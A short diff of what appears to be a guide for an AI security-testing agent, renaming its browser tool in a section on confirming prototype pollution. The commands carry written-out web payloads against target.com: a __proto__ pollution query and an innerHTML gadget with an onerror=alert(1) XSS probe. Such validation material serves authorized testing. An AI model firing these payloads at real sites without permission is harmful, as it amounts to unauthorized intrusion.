@@ -123,13 +123,13 @@ Before confirming exploitability, use the browser to validate in a real browser 
 
 ```bash
 # Test client-side PP: navigate and check Object.prototype
-swarm-browser navigate "https://target.com?__proto__[polluted]=true"
-swarm-browser js "Object.prototype.polluted"
+openswarm-browser navigate "https://target.com?__proto__[polluted]=true"
+openswarm-browser js "Object.prototype.polluted"
 # If returns true → prototype pollution confirmed
 
 # Verify DOM manipulation via prototype pollution gadget
-swarm-browser navigate "https://target.com?__proto__[innerHTML]=<img/src=x onerror=alert(1)>"
-swarm-browser state --screenshot  # capture evidence
+openswarm-browser navigate "https://target.com?__proto__[innerHTML]=<img/src=x onerror=alert(1)>"
+openswarm-browser state --screenshot  # capture evidence
 ```
 
 ## Validation Subagent
